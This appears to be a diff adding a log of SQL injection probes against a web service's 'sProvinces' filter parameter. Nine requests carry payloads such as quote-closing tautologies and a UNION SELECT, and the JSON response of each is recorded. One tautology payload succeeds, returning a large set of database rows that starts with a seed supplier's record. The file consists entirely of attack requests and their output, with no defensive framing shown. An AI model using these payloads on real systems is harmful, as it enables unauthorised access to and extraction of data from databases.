@@ -1,0 +1,10 @@
+REQ v1 v= ON') 200 81 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON')","raOut":[],"raMeta":[]}
+REQ v2 v= ON')) 200 82 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON'))","raOut":[],"raMeta":[]}
+REQ v3 v= ON')) AND 1=1 200 90 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON')) AND 1=1","raOut":[],"raMeta":[]}
+REQ v4 v= ON')) OR 1=1 200 89 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON')) OR 1=1","raOut":[],"raMeta":[]}
+REQ v5 v= ON') OR 1=1-- - 200 92 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR 1=1-- -","raOut":[],"raMeta":[]}
+REQ v6 v= ON' OR '1'='1 200 90 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON' OR '1'='1","raOut":[],"raMeta":[]}
+REQ v7 v= ON') OR ('1'='1 200 97128 | {"bOk":true,"sOut":"","sErr":"","sLog":"sProvinces=ON') OR ('1'='1","raOut":[{"SRC__key":214,"SRC_name":"A'Bunadh Seeds"
+REQ v8 v= ON')) UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- - 200 126 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON')) UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- -","raOut":[],"raMet
+REQ v9 v= ON')) AND 1=2 200 90 | {"bOk":false,"sOut":"","sErr":"","sLog":"sProvinces=ON')) AND 1=2","raOut":[],"raMeta":[]}
+DONE
